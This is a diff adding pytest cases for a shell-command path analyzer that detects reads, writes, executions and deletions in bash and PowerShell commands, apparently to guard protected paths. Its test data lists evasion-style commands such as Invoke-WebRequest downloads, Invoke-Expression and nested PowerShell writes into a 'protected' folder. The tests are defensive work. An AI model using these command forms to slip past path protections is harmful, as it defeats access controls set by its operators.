@@ -70,6 +70,87 @@ def test_interpreter_preload_is_also_exec(tmp_path, command):
     assert accesses == [(tmp_path / "preload.js", "exec"), (tmp_path / "a.js", "exec")]
 
 
+@pytest.mark.parametrize("case", [
+    "bash_env", "start_python", "start_exe", "download", "copy", "move", "expand",
+    "dotnet_write", "invoke_expression", "nested_powershell",
+])
+def test_issue_581_command_forms_expose_protected_accesses(tmp_path, case):
+    source = tmp_path / "source.py"
+    target = tmp_path / "protected" / "evil.py"
+    commands = {
+        "bash_env": (f'FOO=1 python "{target}"', "bash"),
+        "start_python": (f'Start-Process python -ArgumentList "{target}"', "powershell"),
+        "start_exe": (f'Start-Process "{target.with_suffix(".exe")}"', "powershell"),
+        "download": (f'Invoke-WebRequest -Uri https://example.invalid/x -OutFile "{target}"', "powershell"),
+        "copy": (f'Copy-Item "{source}" -Destination "{target}"', "powershell"),
+        "move": (f'Move-Item "{source}" -Destination "{target}"', "powershell"),
+        "expand": (
+            f'Expand-Archive -Path "{source.with_suffix(".zip")}" -DestinationPath "{target.parent}"',
+            "powershell",
+        ),
+        "dotnet_write": (f'[IO.File]::WriteAllText("{target}", "x")', "powershell"),
+        "invoke_expression": (
+            f"Invoke-Expression \"Set-Content -Path '{target}' -Value x\"", "powershell",
+        ),
+        "nested_powershell": (
+            f"powershell -NoProfile -Command \"Set-Content -Path '{target}' -Value x\"", "powershell",
+        ),
+    }
+    command, shell_type = commands[case]
+
+    accesses = extract_shell_path_accesses(command, tmp_path, shell_type=shell_type)
+
+    expected_target = (
+        target.with_suffix(".exe") if case == "start_exe"
+        else target.parent if case == "expand" else target
+    )
+    assert (expected_target, "write" if case in {
+        "download", "copy", "move", "expand", "dotnet_write", "invoke_expression", "nested_powershell",
+    } else "exec") in accesses
+    if case in {"copy", "expand"}:
+        source_path = source.with_suffix(".zip") if case == "expand" else source
+        assert (source_path, "read") in accesses
+    if case == "move":
+        assert (source, "delete") in accesses
+
+
+@pytest.mark.parametrize("case", [
+    "redirect", "ps_array", "named_filepath", "cmd_child", "move_array", "explicit_array",
+    "home_tilde", "iex_command",
+])
+def test_reviewed_powershell_boundaries_expose_the_actual_target(tmp_path, monkeypatch, case):
+    home = tmp_path / "home"
+    monkeypatch.setattr(Path, "home", classmethod(lambda _cls: home))
+    source = tmp_path / "source.txt"
+    target = tmp_path / "protected" / "settings.yaml"
+    commands = {
+        "redirect": f'Start-Process -FilePath C:\\safe\\app.exe -RedirectStandardOutput "{target}"',
+        "ps_array": (
+            f'Start-Process powershell -ArgumentList "-NoProfile","-File","{target.with_suffix(".ps1")}"'
+        ),
+        "named_filepath": f"Start-Process -FilePath python '{target.with_suffix('.py')}'",
+        "cmd_child": f'Start-Process cmd.exe -ArgumentList "/c echo x > {target}"',
+        "move_array": f'Move-Item -Path "{source}","{target}" -Destination "{tmp_path / "archive"}"',
+        "explicit_array": f"Move-Item -Path @('{target}','{source}') -Destination '{tmp_path / 'archive'}'",
+        "home_tilde": "Invoke-WebRequest -Uri https://example.invalid/x -OutFile \"~/.jiuwenswarm/config/x.zip\"",
+        "iex_command": f"Invoke-Expression -Command \"Set-Content -Path '{target}' -Value x\"",
+    }
+    expected = {
+        "redirect": (target, "write"),
+        "ps_array": (target.with_suffix(".ps1"), "exec"),
+        "named_filepath": (target.with_suffix(".py"), "exec"),
+        "cmd_child": (target, "write"),
+        "move_array": (target, "delete"),
+        "explicit_array": (target, "delete"),
+        "home_tilde": (home / ".jiuwenswarm/config/x.zip", "write"),
+        "iex_command": (target, "write"),
+    }
+
+    accesses = extract_shell_path_accesses(commands[case], tmp_path, shell_type="powershell")
+
+    assert expected[case] in accesses
+
+
 def test_unknown_option_keeps_all_possible_script_operands(tmp_path):
     accesses = extract_shell_path_accesses("node --future-option value a.js", tmp_path)
     assert (tmp_path / "a.js", "exec") in accesses
